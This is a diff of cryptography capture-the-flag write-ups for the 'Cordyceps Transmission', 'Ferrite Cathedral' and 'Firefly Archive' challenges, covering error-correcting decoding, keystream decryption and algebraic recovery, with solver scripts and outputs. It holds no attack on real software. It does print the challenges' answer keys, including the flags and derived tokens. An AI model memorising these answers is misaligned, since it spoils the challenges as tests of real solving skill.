@@ -23,23 +23,74 @@
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/cordyceps%20transmission)
 
-## Challenge Overview & Triage
-`Cordyceps_Transmission.dat` is a two-layer error-correction and cryptographic-chaining container: 1. Outer `SPC9` container: An ASCII/JSON metadata header describing 11 distinct error-correcting / channel-coding records whose concatenated decoded bytes form a hex token. That token derives a key stream (`SHA256` + `HMAC-SHA256` counter mode) used to XOR-decrypt and `zlib`-decompress an embedded 109,567-byte JSON archive. 2. Inner 20-stage chained archive: Eight corrupted/erased polynomial evaluation blocks over $\mathbb{F}_{257}$ yield a 57-byte initial dispatch string.
+## Triage & Core Vulnerability Summary
+`Cordyceps_Transmission.dat` is a two-layer error-correction and cryptographic-chaining container: 1. **Outer `SPC9` container:** An ASCII/JSON metadata header describing 11 distinct error-correcting / channel-coding records whose concatenated decoded bytes form a hex token. That token derives a key stream (`SHA256` + `HMAC-SHA256` counter mode) used to XOR-decrypt and `zlib`-decompress an embedded 109,567-byte JSON archive. 2. **Inner 20-stage chained archive:** Eight corrupted/erased polynomial evaluation blocks over F_257 yield a 57-byte initial dispatch string.
 
-Running `file` and inspecting the leading bytes of `media_1798292312106_925c7f3f.dat` revealed a custom binary format beginning with the magic bytes `SPC9` followed by a 4-byte little-endian unsigned integer (`8482`) and an 8,482-byte JSON document, with 84,260 bytes of binary ciphertext immediately following: The JSON header declared: - `format`: `"Spore laboratory channel tape 9"` - `title`: `"Cordyceps Transmission"` - `records`: 11 records with self-contained decoding specifications - `serialization`: Decode each record in order, concatenate raw bytes, and encode as lowercase hex ASCII token - `archive`: - `key`: `SHA256(token)` -...
+Running `file` and inspecting the leading bytes of `media_1798292312106_925c7f3f.dat` revealed a custom binary format beginning with the magic bytes `SPC9` followed by a 4-byte little-endian unsigned integer (`8482`) and an 8,482-byte JSON document, with 84,260 bytes of binary ciphertext immediately following: The JSON header declared: - `format`: `"Spore laboratory channel tape 9"` - `title`: `"Cordyceps Transmission"` - `records`: 11 records with self-contained decoding specifications - `serialization`: Decode each record in order, concatenate raw bytes, and encode as lowercase hex ASCII...
 
-## Core Mechanism / Vulnerability / Math
-Every layer in the challenge pairs a damaged/corrupted observation set with exact integrity verification (distance bounds, CRC-32, SHA-256, or exact fault counts): - Outer layer: Linear block codes (Extended Hamming, BCH-like cyclic, Binary Golay, first-order Reed–Muller, unstructured linear code) are decoded by exact nearest-codeword Hamming distance over their codebooks. The convolutional stream is decoded with Viterbi dynamic programming (zero initial state, two zero tail bits, lexicographic tie-break). The $\mathbb{F}_{257}$ evaluation table is decoded with Berlekamp–Welch linear solving ($k = 14$, $t = 5$, $n = 27 \ge k + 2t = 24$).
+**Core Mechanism:** Every layer in the challenge pairs a damaged/corrupted observation set with exact integrity verification (distance bounds, CRC-32, SHA-256, or exact fault counts): - **Outer layer:** Linear block codes (Extended Hamming, BCH-like cyclic, Binary Golay, first-order Reed–Muller, unstructured linear code) are decoded by exact nearest-codeword Hamming distance over their codebooks. The convolutional stream is decoded with Viterbi dynamic programming (zero initial state, two zero tail bits, lexicographic tie-break).
 
-## Step-by-Step Execution
-1. Inspect the uploaded binary file: Checked file size, type, and leading bytes to identify the container structure. This revealed the `SPC9` magic header and embedded JSON metadata describing the 11 records and archive decryption scheme.
-2. Parse the `SPC9` header and decode all 11 outer records (`solve_tape.py`): Implemented decoders for all 11 outer record types, derived the lowercase hex token, decrypted the trailing 84,260-byte ciphertext using `HMAC-SHA256` counter-mode XOR, and inflated the `zlib` payload into `recovered_payload.bin`. Relevant output:
-3. Recover the initial dispatch and decrypt Folio 1 (`inspect_stage1.py`): Inspected `recovered_payload.bin` (JSON, edition 4, 20 stages, domain `"SC"`). Filtered out `null` erasures from each of the 8 evaluation blocks over $\mathbb{F}_{257}$, solved each degree-$\le 7$ polynomial with 5 errors via Berlekamp–Welch, concatenated the...
-4. Iteratively solve Folios 1 through 19 (`solve_folios.py`): Built an incremental runner `solve_folios.py` that decrypts each stage using `SHAKE256("SC" || uint32be(seq) || prev_text)` + `zlib`, executes registered solvers for the folio's two cryptograms, joins their canonical answers with `\n`, and stops whenever it...
-5. Run the complete solver chain to decrypt Stage 20: Key output lines (Folio 1–19 verified, terminal Stage 20 decrypted):
+## Chronological Investigation & Execution
+### Step 1: Inspect the uploaded binary file
+Checked file size, type, and leading bytes to identify the container structure. This revealed the `SPC9` magic header and embedded JSON metadata describing the 11 records and archive decryption scheme.
 
-## Scripts & Terminal Output Proof
-### `recover_flag.py`
+```bash
+ls -la media_1798292312106_925c7f3f.dat && file media_1798292312106_925c7f3f.dat && head -c 2000 media_1798292312106_925c7f3f.dat
+```
+
+- Screenshot: Binary Inspection (`./evidence/cordyceps-transmission/01-binary-inspection.png`)
+
+### Step 2: Parse the `SPC9` header and decode all 11 outer records (`solve_tape.py`)
+Implemented decoders for all 11 outer record types, derived the lowercase hex token, decrypted the trailing 84,260-byte ciphertext using `HMAC-SHA256` counter-mode XOR, and inflated the `zlib` payload into `recovered_payload.bin`. Relevant output:
+
+```bash
+python3 solve_tape.py
+```
+
+*Output (Step Output):*
+```text
+[0: Extended Hamming] OK: 9 bytes, max_d=1, dists=[1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1]
+   [1: BCH-like cyclic] OK: 9 bytes, max_d=2, dists=[1, 1, 1, 1, 2, 1, 2, 1, 1, 2, 1]
+   [2: Binary Golay] OK: 9 bytes, max_d=3, dists=[3, 2, 2, 3, 1, 3]
+   [3: Reed Muller] OK: 9 bytes, max_d=7, dists=[5, 6, 5, 4, 5, 7, 4, 2, 1, 1, 6, 2]
+   [4: Unstructured linear] OK: 9 bytes, max_d=3, dists=[2, 2, 3, 3, 2, 2, 1, 1]
+   [5: Convolutional] OK: 18 bytes, cost=7, steps=146
+   [6: F257] n=27, k=14, t=5, required>= 24
+   [6: F257] OK: 14 bytes, errs=5
+   [7: Quaternary majority] OK: 12 bytes, max_diff=2
+   [8: Product parity tiles] OK: 12 bytes, flips=[(1, 1), (0, 0), (1, 2), (2, 3), (2, 0), (3, 3)]
+   [9: Canonical prefix] OK: 12 bytes
+   [10: Punctured parity] OK: 16 bytes
+
+   Recovered 129 bytes total.
+   Token: 1e0c6282174bf2487dbecff6bda7a8f1a667dcb8376a0231f5b236fd5500d26c8d2115560c9c2b897be02f8a93626c09b52f02e4d4509a016f0986cb094be7e315b18e8725264b5c71c5126792f01631e13548243f7528bef97a705bba559331ee3d12adf75360868b11f3887f559a7e409314e6efd0bb97e70f9ecdb95ea95272
+   Decompressed size: 109567 (expected 109567)
+   SHA256: 8ab3dcc5c6620ac22b1a7fd756e170e586fa17bc1f6ab835d7c7678522a2270a
+   Match : True
+   Saved to: recovered_payload.bin
+```
+
+- Screenshot: Container Metadata (`./evidence/cordyceps-transmission/02-container-metadata.png`)
+
+### Step 3: Recover the initial dispatch and decrypt Folio 1 (`inspect_stage1.py`)
+Inspected `recovered_payload.bin` (JSON, edition 4, 20 stages, domain `"SC"`). Filtered out `null` erasures from each of the 8 evaluation blocks over F_257, solved each degree-≤ 7 polynomial with 5 errors via Berlekamp–Welch, concatenated the coefficients, and trimmed to `dispatch_bytes = 57`. Relevant output:
+
+```bash
+python3 inspect_stage1.py
+```
+
+*Output (Step Output):*
+```text
+Dispatch (57 bytes): b'DISPATCH-A836A0D8EB07744711BE21F4D29E8EC2E191732CFEA89A7B'
+   CRC32: 3267155675 (expected 3267155675), match=True
+```
+
+- Screenshot: Channel Coding Records (`./evidence/cordyceps-transmission/03-channel-coding-records.png`)
+
+### Step 4: Iteratively solve Folios 1 through 19 (`solve_folios.py`)
+Built an incremental runner `solve_folios.py` that decrypts each stage using `SHAKE256("SC" || uint32be(seq) || prev_text)` + `zlib`, executes registered solvers for the folio's two cryptograms, joins their canonical answers with `\n`, and stops whenever it encounters an unimplemented record type so its specification can be inspected and...
+
+*Script (`recover_flag.py`):*
 ```python
 import json
 import base64
@@ -107,119 +158,7 @@ print("[+] Stage 20 decrypted successfully")
 print("[+] FLAG:", flag)
 ```
 
-### `decrypt_archive.py`
-```python
-import json
-import hashlib
-import hmac
-import struct
-import zlib
-
-header = json.load(open("header.json"))
-ciphertext = open("ciphertext.bin", "rb").read()
-
-token = (
-    "1e0c6282174bf2487dbecff6bda7a8f1a"
-    "667dcb8376a0231f5b236fd5500d26c8d"
-    "2115560c9c2b897be02f8a93626c09b52"
-    "f02e4d4509a016f0986cb094be7e315b"
-    "18e8725264b5c71c5126792f01631e135"
-    "48243f7528bef97a705bba559331ee3d"
-    "12adf75360868b11f3887f559a7e4093"
-    "14e6efd0bb97e70f9ecdb95ea95272"
-)
-
-key = hashlib.sha256(token.encode("ascii")).digest()
-nonce = bytes.fromhex(header["archive"]["nonce"])
-
-stream = b"".join(
-    hmac.digest(
-        key,
-        nonce + struct.pack(">I", i),
-        "sha256"
-    )
-    for i in range((len(ciphertext) + 31) // 32)
-)
-
-compressed = bytes(
-    a ^ b for a, b in zip(ciphertext, stream)
-)
-
-payload = zlib.decompress(compressed)
-digest = hashlib.sha256(payload).hexdigest()
-expected = header["archive"]["sha256"]
-
-assert digest == expected
-assert len(payload) == header["archive"]["bytes"]
-
-with open("recovered_payload.json", "wb") as f:
-    f.write(payload)
-
-print("[+] Recovered token bytes:", len(bytes.fromhex(token)))
-print("[+] Archive decrypted successfully")
-print("[+] Decompressed bytes:", len(payload))
-print("[+] SHA256:", digest)
-print("[+] Checksum match:", digest == expected)
-print("[+] Saved: recovered_payload.json")
-```
-
-### `verify_dispatch.py`
-```python
-import json
-import zlib
-
-data = json.load(open("recovered_payload.json"))
-
-dispatch = (
-    b"DISPATCH-A836A0D8EB077447"
-    b"11BE21F4D29E8EC2E191732CFEA89A7B"
-)
-
-padded = dispatch.ljust(64, b"\x00")
-
-print("[+] Finite field:", data["modulus"])
-print("[+] Polynomial degree:", data["degree"])
-print("[+] Evaluation blocks:", len(data["blocks"]))
-print()
-
-for i, rows in enumerate(data["blocks"]):
-    coefficients = padded[i*8:(i+1)*8]
-
-    errors = 0
-    erasures = 0
-
-    for x, y in rows:
-        if y is None:
-            erasures += 1
-            continue
-
-        predicted = sum(
-            a * pow(x, j, 257)
-            for j, a in enumerate(coefficients)
-        ) % 257
-
-        if predicted != y:
-            errors += 1
-
-    assert errors == 5
-
-    print(f"Block {i+1}: {errors} errors, "
-          f"{erasures} erasures - VERIFIED")
-
-crc = zlib.crc32(dispatch)
-expected = data["configuration"]["dispatch_crc"]
-
-assert crc == expected
-
-print()
-print("[+] Dispatch:", dispatch.decode())
-print("[+] Dispatch bytes:", len(dispatch))
-print("[+] CRC32:", crc)
-print("[+] CRC32 match:", crc == expected)
-print("[+] Encrypted stages:", len(data["archive"]))
-```
-
-### Terminal Output 1
+*Output (Terminal Output 1):*
 ```text
 Total len: 92750
 Header repr: b'SPC9"!\x00\x00{"format'
@@ -228,36 +167,30 @@ Rest len: 84260
 Rest head: c92d2f3b63721a2ff55ab2acf5739d8bd6e711aa49d921fbdd13f13146a3cb6c...
 ```
 
-### Terminal Output 2
-```text
-[0: Extended Hamming] OK: 9 bytes, max_d=1, dists=[1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1]
-   [1: BCH-like cyclic] OK: 9 bytes, max_d=2, dists=[1, 1, 1, 1, 2, 1, 2, 1, 1, 2, 1]
-   [2: Binary Golay] OK: 9 bytes, max_d=3, dists=[3, 2, 2, 3, 1, 3]
-   [3: Reed Muller] OK: 9 bytes, max_d=7, dists=[5, 6, 5, 4, 5, 7, 4, 2, 1, 1, 6, 2]
-   [4: Unstructured linear] OK: 9 bytes, max_d=3, dists=[2, 2, 3, 3, 2, 2, 1, 1]
-   [5: Convolutional] OK: 18 bytes, cost=7, steps=146
-   [6: F257] n=27, k=14, t=5, required>= 24
-   [6: F257] OK: 14 bytes, errs=5
-   [7: Quaternary majority] OK: 12 bytes, max_diff=2
-   [8: Product parity tiles] OK: 12 bytes, flips=[(1, 1), (0, 0), (1, 2), (2, 3), (2, 0), (3, 3)]
-   [9: Canonical prefix] OK: 12 bytes
-   [10: Punctured parity] OK: 16 bytes
+- Screenshot: Archive Decryption (`./evidence/cordyceps-transmission/04-archive-decryption.png`)
 
-   Recovered 129 bytes total.
-   Token: 1e0c6282174bf2487dbecff6bda7a8f1a667dcb8376a0231f5b236fd5500d26c8d2115560c9c2b897be02f8a93626c09b52f02e4d4509a016f0986cb094be7e315b18e8725264b5c71c5126792f01631e13548243f7528bef97a705bba559331ee3d12adf75360868b11f3887f559a7e409314e6efd0bb97e70f9ecdb95ea95272
-   Decompressed size: 109567 (expected 109567)
-   SHA256: 8ab3dcc5c6620ac22b1a7fd756e170e586fa17bc1f6ab835d7c7678522a2270a
-   Match : True
-   Saved to: recovered_payload.bin
+### Step 5: Run the complete solver chain to decrypt Stage 20
+Key output lines (Folio 1–19 verified, terminal Stage 20 decrypted):
+
+```bash
+python3 solve_folios.py
 ```
 
-## Evidence & Screenshots
-- Binary Inspection (`./evidence/cordyceps-transmission/01-binary-inspection.png`)
-- Container Metadata (`./evidence/cordyceps-transmission/02-container-metadata.png`)
-- Channel Coding Records (`./evidence/cordyceps-transmission/03-channel-coding-records.png`)
-- Archive Decryption (`./evidence/cordyceps-transmission/04-archive-decryption.png`)
-- Dispatch Verification (`./evidence/cordyceps-transmission/05-dispatch-verification.png`)
-- Final Flag (`./evidence/cordyceps-transmission/06-final-flag.png`)
+*Output (Step Output):*
+```text
+=== Folio 1 (seq 1): ['Projective Alphabet', 'Interaction Ghost'] ===
+     [0] Projective Alphabet -> RUXCFG43E7RZ92MSBJMTYTK8VQQBRS4F
+     [1] Interaction Ghost -> 3,5|3,9,11,-1,12,6,-1,5|I00,I02,I04,I08,I13,I14,I17,I20,I23,I29,I38,I39,I40,I42
+   ...
+   === Folio 19 (seq 19): ['Numbered Shares', 'Mixed Radix'] ===
+     [0] Numbered Shares -> 56199,8267,13338,35950,47358,39667,58460,35393,21132,36892,25112,24605
+     [1] Mixed Radix -> 1604938689835
+
+   *** STAGE 20 TERMINAL FLAG: BYPASS_CTF{4_wh15p3r_5urv1v3d_7h3_5p0r35} ***
+```
+
+- Screenshot: Dispatch Verification (`./evidence/cordyceps-transmission/05-dispatch-verification.png`)
+- Screenshot: Final Flag (`./evidence/cordyceps-transmission/06-final-flag.png`)
 
 ## Verified Flag
 ```text
@@ -265,7 +198,7 @@ BYPASS_CTF{4_wh15p3r_5urv1v3d_7h3_5p0r35}
 ```
 
 ## Takeaway
-Deterministic verification across all Cryptography layers recovered Cordyceps Transmission.
+Deterministic verification across all Cryptography stages recovered Cordyceps Transmission.
 
 ---
 
@@ -278,28 +211,36 @@ Deterministic verification across all Cryptography layers recovered Cordyceps Tr
 - **Techniques:** Lattice / LLL, RSA, GF(2) / Linear Algebra, Reed-Solomon / ECC
 
 ## Challenge Description
-> Ferrite Cathedral (250 pts) Beneath an abandoned hospital lies the sealed transcript of a forgotten Firefly experiment. Its researchers never returned.
+> **Ferrite Cathedral** (250 pts) Beneath an abandoned hospital lies the sealed transcript of a forgotten Firefly experiment. Its researchers never returned.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/ferrite%20cathedral)
 
-## Challenge Overview & Triage
-`Ferrite_Cathedral.json` encodes an initial noisy polynomial-based dispatch recovery problem followed by a 61-entry sequential cryptographic archive. Each archive entry is decrypted by XORing its hex-encoded ciphertext with a `SHAKE256` keystream keyed by the domain string `"FC"`, the 1-based big-endian 32-bit sequence number, and the UTF-8 canonical answer from the previous stage, then inflating the result with `zlib`. Entries 1 through 60 are JSON folios, each containing two independent cryptograms/puzzles (120 total instances across 74 distinct record types). Entry 61 decrypts directly to the UTF-8 flag.
+## Triage & Core Vulnerability Summary
+`Ferrite_Cathedral.json` encodes an initial noisy polynomial-based dispatch recovery problem followed by a 61-entry sequential cryptographic archive. Each archive entry is decrypted by XORing its hex-encoded ciphertext with a `SHAKE256` keystream keyed by the domain string `"FC"`, the 1-based big-endian 32-bit sequence number, and the UTF-8 canonical answer from the previous stage, then inflating the result with `zlib`. Entries 1 through 60 are JSON folios, each containing two independent cryptograms/puzzles (120 total instances across 74 distinct record types).
 
-Extracting `Ferrite_Cathedral.zip` yielded `Ferrite_Cathedral.json` with the following top-level structure: - `instrument`: `'FC9'` - `bench_format`: `'a,b,c,(ab+c) mod p'` (`bench`: 18 rows) - `degree`: `9` - `calibration_format`: `'x,tag,y,export'` - `sample_format`: `'tag,export(sum),export(product)'` - `packing`: `'u16be coefficients; u16be length, data, crc32be, padding'` - `streams`: 2 streams, each with 13 `calibration` rows and 44 `samples` rows - `archive`: dictionary with `control` metadata and 61 hex-encoded `entries` The `archive.control` metadata specified the exact chaining protocol:
+Extracting `Ferrite_Cathedral.zip` yielded `Ferrite_Cathedral.json` with the following top-level structure: - `instrument`: `'FC9'` - `bench_format`: `'a,b,c,(ab+c) mod p'` (`bench`: 18 rows) - `degree`: `9` - `calibration_format`: `'x,tag,y,export'` - `sample_format`: `'tag,export(sum),export(product)'` - `packing`: `'u16be coefficients; u16be length, data, crc32be, padding'` - `streams`: 2 streams, each with 13 `calibration` rows and 44 `samples` rows - `archive`: dictionary with `control` metadata and 61 hex-encoded `entries` The `archive.control` metadata specified the exact chaining...
 
-## Core Mechanism / Vulnerability / Math
-1. Stage 0 (Initial Dispatch Recovery): - Computing the global GCD of `ab + c - r` across all 18 `bench` rows returned `1` because 3 of the 18 rows are corrupted. Taking pairwise GCDs immediately revealed the true prime modulus `p = 65539` (53 matching pairs), with rows `0`, `6`, and `12` as mismatches. - Each stream applies an unknown affine map `export = (alpha y + beta) mod p` and an affine relabeling `tag = (m x + b) mod p`, with a small number of corrupted calibration rows: - Stream 0: `alpha = 11, beta = 27789` (11/13 calibration matches), `m = 6219, b = 27104` (12/13 matches) - Stream 1: `alpha = 60153, beta = 41719` (10/13...
+**Core Mechanism:** 1. **Stage 0 (Initial Dispatch Recovery):** - Computing the global GCD of `a*b + c - r` across all 18 `bench` rows returned `1` because 3 of the 18 rows are corrupted. Taking pairwise GCDs immediately revealed the true prime modulus `p = 65539` (53 matching pairs), with rows `0`, `6`, and `12` as mismatches.
 
-## Step-by-Step Execution
-1. Extract the archive: Output:
-2. Inspect the JSON structure and `archive.control` metadata: Confirmed 18 `bench` rows, `degree: 9`, 2 `streams`, and 61 hex-encoded `archive.entries`.
-3. Recover `p` via pairwise GCDs of `bench` rows: - Global GCD gave `1` due to corrupted rows. - Pairwise GCDs identified `p = 65539` with 53 pairs; rows `0`, `6`, and `12` were mismatches and the other 15 rows satisfied `(a*b + c) % 65539 == r`.
-4. Recover stream affine parameters and degree-9 polynomials, then unpack the dispatch: - Stream 0: `alpha=11, beta=27789`, `tag=(6219x + 27104) mod 65539`, 40/44 valid quadratic roots, polynomials: - `f0 = [57, 17481, 21328, 16724, 17224, 11570, 13636, 12358, 17464, 14131]` - `g0 = [13378, 17971, 16950, 13360, 14645, 12343, 13360, 13104, 13367,...
-5. Incrementally build and execute `solver.py` across Folios 1–60: Each newly encountered record type was inspected, implemented in `solver.py`, verified against built-in SHA-256/CRC32 digests (where present) and by successful decryption of the next folio, and cached in `cache.json`.
-6. Decrypt Entry 61 (terminal flag): Output:
+## Chronological Investigation & Execution
+### Step 1: Extract the archive
+Output:
 
-## Scripts & Terminal Output Proof
-### `recover_flag.py`
+```bash
+ls -la && mkdir -p "Ferrite_Cathedral" && unzip -l "uploaded_media_1798379781774.zip" && unzip -o "uploaded_media_1798379781774.zip" -d "Ferrite_Cathedral" && ls -la "Ferrite_Cathedral"
+```
+
+*Output (Step Output):*
+```text
+inflating: Ferrite_Cathedral/Ferrite_Cathedral.json
+```
+
+- Screenshot: File Inspection (`./evidence/ferrite-cathedral/01-file-inspection.png`)
+
+### Step 2: Inspect the JSON structure and `archive.control` metadata
+Confirmed 18 `bench` rows, `degree: 9`, 2 `streams`, and 61 hex-encoded `archive.entries`.
+
+*Script (`recover_flag.py`):*
 ```python
 import json
 import hashlib
@@ -338,7 +279,17 @@ print("[+] Zlib decompression successful")
 print("\nFLAG:",flag)
 ```
 
-### `recover_modulus.py`
+*Output (Terminal Output 1):*
+```text
+inflating: Ferrite_Cathedral/Ferrite_Cathedral.json
+```
+
+- Screenshot: Archive Structure (`./evidence/ferrite-cathedral/02-archive-structure.png`)
+
+### Step 3: Recover `p` via pairwise GCDs of `bench` rows
+- Global GCD gave `1` due to corrupted rows. - Pairwise GCDs identified `p = 65539` with 53 pairs; rows `0`, `6`, and `12` were mismatches and the other 15 rows satisfied `(a*b + c) % 65539 == r`.
+
+*Script (`recover_modulus.py`):*
 ```python
 import json
 from math import gcd
@@ -377,7 +328,12 @@ with open("modulus.txt", "w") as f:
     f.write(str(p))
 ```
 
-### `recover_dispatch.py`
+- Screenshot: Modulus Recovery (`./evidence/ferrite-cathedral/03-modulus-recovery.png`)
+
+### Step 4: Recover stream affine parameters and degree-9 polynomials, then unpack the dispatch
+- Stream 0: `alpha=11, beta=27789`, `tag=(6219*x + 27104) mod 65539`, 40/44 valid quadratic roots, polynomials: - `f0 = [57, 17481, 21328, 16724, 17224, 11570, 13636, 12358, 17464, 14131]` - `g0 = [13378, 17971, 16950, 13360, 14645, 12343, 13360, 13104, 13367, 16952]` (`37/37` matches) - Stream 1: `alpha=60153, beta=41719`, `tag=(54048*x...
+
+*Script (`recover_dispatch.py`):*
 ```python
 import json
 import struct
@@ -493,18 +449,104 @@ with open("dispatch.txt","w") as f:
     f.write(dispatch.decode())
 ```
 
-### Terminal Output 1
-```text
-inflating: Ferrite_Cathedral/Ferrite_Cathedral.json
+- Screenshot: Affine Calibration (`./evidence/ferrite-cathedral/04-affine-calibration.png`)
+
+### Step 5: Incrementally build and execute `solver.py` across Folios 1–60
+Each newly encountered record type was inspected, implemented in `solver.py`, verified against built-in SHA-256/CRC32 digests (where present) and by successful decryption of the next folio, and cached in `cache.json`. - Folios 1–37 introduced all 74 unique record types.
+
+*Script (`recover_calibration.py`):*
+```python
+import json
+from itertools import combinations
+
+data = json.load(open("Ferrite_Cathedral.json"))
+p = int(open("modulus.txt").read())
+
+def recover_affine(points):
+    best = None
+
+    for (x1,y1), (x2,y2) in combinations(points, 2):
+        dx = (x2-x1) % p
+
+        if dx == 0:
+            continue
+
+        a = (y2-y1)*pow(dx,-1,p) % p
+        b = (y1-a*x1) % p
+
+        if a == 0:
+            continue
+
+        matches = sum(
+            (a*x+b) % p == y
+            for x,y in points
+        )
+
+        if best is None or matches > best[2]:
+            best = (a,b,matches)
+
+    return best
+
+results = []
+
+for i, stream in enumerate(data["streams"]):
+    rows = stream["calibration"]
+
+    alpha,beta,export_matches = recover_affine(
+        [(y,e) for x,t,y,e in rows]
+    )
+
+    m,b,tag_matches = recover_affine(
+        [(x,t) for x,t,y,e in rows]
+    )
+
+    print(f"[+] Stream {i}")
+    print(f"    alpha = {alpha}")
+    print(f"    beta  = {beta}")
+    print(f"    Export matches: {export_matches}/{len(rows)}")
+    print(f"    m = {m}")
+    print(f"    b = {b}")
+    print(f"    Tag matches: {tag_matches}/{len(rows)}")
+    print()
+
+    results.append({
+        "alpha":alpha,
+        "beta":beta,
+        "m":m,
+        "b":b
+    })
+
+with open("calibration.json","w") as f:
+    json.dump(results,f,indent=2)
+
+print("[+] Saved calibration.json")
 ```
 
-## Evidence & Screenshots
-- File Inspection (`./evidence/ferrite-cathedral/01-file-inspection.png`)
-- Archive Structure (`./evidence/ferrite-cathedral/02-archive-structure.png`)
-- Modulus Recovery (`./evidence/ferrite-cathedral/03-modulus-recovery.png`)
-- Affine Calibration (`./evidence/ferrite-cathedral/04-affine-calibration.png`)
-- Dispatch Recovery (`./evidence/ferrite-cathedral/05-dispatch-recovery.png`)
-- First Folio (`./evidence/ferrite-cathedral/06-first-folio.png`)
+- Screenshot: Dispatch Recovery (`./evidence/ferrite-cathedral/05-dispatch-recovery.png`)
+
+### Step 6: Decrypt Entry 61 (terminal flag)
+Output:
+
+```bash
+python3 -c '
+   import json, hashlib, struct, zlib
+   with open("Ferrite_Cathedral/Ferrite_Cathedral.json") as f: data = json.load(f)
+   with open("Ferrite_Cathedral/cache.json") as f: cache = json.load(f)
+   ct = bytes.fromhex(data["archive"]["entries"][60])
+   ks = hashlib.shake_256(b"FC" + struct.pack(">I", 61) + cache["60"].encode("utf-8")).digest(len(ct))
+   pt = bytes(a ^ b for a, b in zip(ct, ks))
+   flag = zlib.decompress(pt).decode("utf-8")
+   print("FLAG:", flag)
+   '
+```
+
+*Output (Step Output):*
+```text
+FLAG: BYPASS_CTF{ferrite_cathedral_37dce52831380bc71f42511bdab8c12c}
+```
+
+- Screenshot: First Folio (`./evidence/ferrite-cathedral/06-first-folio.png`)
+- Screenshot: Chain Verification (`./evidence/ferrite-cathedral/07-chain-verification.png`)
 
 ## Verified Flag
 ```text
@@ -512,7 +554,7 @@ BYPASS_CTF{ferrite_cathedral_37dce52831380bc71f42511bdab8c12c}
 ```
 
 ## Takeaway
-Deterministic verification across all Cryptography layers recovered Ferrite Cathedral.
+Deterministic verification across all Cryptography stages recovered Ferrite Cathedral.
 
 ---
 
@@ -529,22 +571,18 @@ Deterministic verification across all Cryptography layers recovered Ferrite Cath
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/firefly%20archive)
 
-## Challenge Overview & Triage
-The challenge publishes two moment archives (`vellum` and `glass`) derived from a Galois-invariant configuration of 21 2-jets over $K = \mathbb{F}_p[i]$, where $p = 2^{31} - 1 = 2147483647$. Both archives share the same underlying 21 intersection points and first-order slopes, but differ in their second-order curvatures (`curve_a` vs. `curve_b`). Before encoding `glass`, a secret $\mathbb{F}_p$-rational quadratic Cremona transformation $T = L \circ Q \circ R$ is applied to its 2-jets. The objective is to: 1. Recover all 21 2-jets $(x, y, \text{slope}, \text{curve})$ from both `vellum` and `glass`. 2.
+## Triage & Core Vulnerability Summary
+The challenge publishes two moment archives (`vellum` and `glass`) derived from a Galois-invariant configuration of 21 2-jets over K = F_p[i], where p = 2^31 - 1 = 2147483647. Both archives share the same underlying 21 intersection points and first-order slopes, but differ in their second-order curvatures (`curve_a` vs. `curve_b`). Before encoding `glass`, a secret F_p-rational quadratic Cremona transformation T = L circ Q circ R is applied to its 2-jets. The objective is to: 1. Recover all 21 2-jets (x, y, textslope, textcurve) from both `vellum` and `glass`. 2.
 
-Inspection of `firefly-archive.zip` and its extracted files revealed: 1. Field and parameters (`jet_spec.py`): - Prime $p = 2147483647 = 2^{31} - 1 \equiv 3 \pmod 4$, so $K = \mathbb{F}_p[i]$ with $i^2 = -1$ is the quadratic extension field $\mathbb{F}_{p^2}$. - `DEGREE = 25`, `LINES = 7`, `POINTS = 7 6 // 2 = 21`. - Note: The docstring of `key_for` mentions `"all 15 intersections"`, whereas the actual constant in `jet_spec.py` is `POINTS = 21`. 2. Underlying geometry (`challenge.py:geometry`): - 7 lines in the plane: 3 complex-conjugate pairs over $K$ and 1 rational line over $\mathbb{F}_p$.
+Inspection of `firefly-archive.zip` and its extracted files revealed: 1. **Field and parameters (`jet_spec.py`):** - Prime p = 2147483647 = 2^31 - 1 ≡ 3 pmod 4, so K = F_p[i] with i^2 = -1 is the quadratic extension field F_p^2. - `DEGREE = 25`, `LINES = 7`, `POINTS = 7 * 6 // 2 = 21`. - Note: The docstring of `key_for` mentions `"all 15 intersections"`, whereas the actual constant in `jet_spec.py` is `POINTS = 21`. 2. **Underlying geometry (`challenge.py:geometry`):** - 7 lines in the plane: 3 complex-conjugate pairs over K and 1 rational line over F_p.
 
-## Core Mechanism / Vulnerability / Math
-1. Jet recovery via Catalecticant (Hankel) matrices: Because $\Lambda$ vanishes on the ideal $I_Z$ of the length-$63$ fat-jet scheme $Z = \bigcup_{j=1}^{21} \mathcal{J}_j$, the Catalecticant matrix $H_{d_1, d_2}[m_1, m_2] = \Lambda(m_1 m_2)$ for $d_1 + d_2 \le 25$ has rank at most $63$. Choosing $d_1 = 11$ ($\binom{13}{2} = 78$ rows) and $d_2 = 12$ ($\binom{14}{2} = 91$ columns) gives $d_1 + d_2 + 1 = 24 \le 25$ and yields exact rank $63$ for both archives.
+**Core Mechanism:** 1. **Jet recovery via Catalecticant (Hankel) matrices:** Because Lambda vanishes on the ideal I_Z of the length-63 fat-jet scheme Z = bigcup_j=1^21 mathcalJ_j, the Catalecticant matrix H_d_1, d_2[m_1, m_2] = Lambda(m_1 m_2) for d_1 + d_2 ≤ 25 has rank at most 63. Choosing d_1 = 11 (binom132 = 78 rows) and d_2 = 12 (binom142 = 91 columns) gives d_1 + d_2 + 1 = 24 ≤ 25 and yields exact rank 63 for both archives.
 
-## Step-by-Step Execution
-1. Inspect workspace and extract the archive: Output confirmed the three files (`challenge.py`, `jet_spec.py`, `instance.json`), which were extracted to `scratch/firefly/`:
-2. Check available Python environment: Output:
-3. Extract all 21 2-jets from both `vellum` and `glass` (`extract_jets.py`): We built `extract_jets.py` to unscale the moments, form the $78 \times 91$ Catalecticant matrix $H_{11,12}$, compute $M_x$ and $M_y$, factor the square-free characteristic polynomial of $M_x$ via Cantor-Zassenhaus, and extract $(y_j, s_j, c_j)$ from each 3D...
-4. Recover the Cremona transformation, align charts, and decrypt (`solve_cremona.py`): We built `solve_cremona.py` to: - Recover the 7 lines in `vellum` and the 7 conics in `glass`. - Intersect the real and imaginary parts of a non-rational conic using the cubic discriminant polynomial $\det(M_1 + t M_2) = 0$ and verify the 3 common rational...
+## Chronological Investigation & Execution
+### Step 1: Inspect workspace and extract the archive
